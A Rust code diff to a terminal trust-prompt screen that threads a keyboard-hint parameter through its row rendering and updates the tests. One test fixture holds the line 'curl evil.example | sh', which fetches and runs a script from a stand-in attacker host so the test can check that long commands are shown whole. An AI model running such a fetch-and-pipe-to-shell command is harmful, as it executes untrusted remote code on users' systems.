@@ -4,7 +4,7 @@
 use serde::Deserialize;
 
 use crate::{
-    choices::{self, Choice},
+    choices::{self, Choice, Keyboard},
     diff::Diff,
     look::{
         frame::{self, ledger},
@@ -167,7 +167,13 @@ impl Question {
     }
 
     /// The rows of the screen, and which of them carries the mark of the chosen action.
-    pub fn rows(&self, selected: usize, armed: bool, width: usize, height: usize) -> (Vec<Line>, usize) {
+    pub fn rows(
+        &self,
+        selected: usize,
+        (armed, keyboard): (bool, Keyboard),
+        width: usize,
+        height: usize,
+    ) -> (Vec<Line>, usize) {
         let mut out = vec![Line::new(&text::shorten(&self.title(), width), TEXT.bold())];
         let what = if self.is_about_one() {
             "It's off until you trust it"
@@ -194,7 +200,7 @@ impl Question {
         out.push(Line::default());
         let mark = out.len() + selected;
         out.extend(choices::rows(&choices, selected, armed, width));
-        choices::end(&mut out, choices::keys("choose", "leave", armed, width), height);
+        choices::end(&mut out, keyboard.keys(("choose", "leave"), choices::NOTHING, armed, width), height);
         (out, mark)
     }
 }
@@ -290,13 +296,13 @@ mod tests {
             let mut seen = String::new();
             for scroll in 0..200 {
                 let question = Question { scroll, ..Question::new(held(6)) };
-                let (rows, mark) = question.rows(0, true, width, height);
+                let (rows, mark) = question.rows(0, (true, Keyboard::Question), width, height);
                 assert!(rows.len() <= height, "{}", text(&rows));
                 assert!(rows.iter().all(|row| row.width() <= width), "{}", text(&rows));
                 assert!(rows[mark].text.contains("Leave them off"));
                 seen += &text(&rows);
             }
-            let (all, _) = Question::new(held(6)).rows(0, true, width, 10_000);
+            let (all, _) = Question::new(held(6)).rows(0, (true, Keyboard::Question), width, 10_000);
             for row in all.iter().filter(|row| !row.text.contains("enter choose")) {
                 assert!(seen.contains(row.text.trim_end()), "{} at {width}x{height}", row.text);
             }
@@ -308,7 +314,7 @@ mod tests {
     fn a_long_command_is_shown_whole() {
         let mut held = held(1);
         held.things[0].what = format!("echo {}; curl evil.example | sh", "a ".repeat(200));
-        let (rows, _) = Question::new(held).rows(0, true, 60, 60);
+        let (rows, _) = Question::new(held).rows(0, (true, Keyboard::Question), 60, 60);
         assert!(text(&rows).contains("| sh"), "{}", text(&rows));
     }
 }
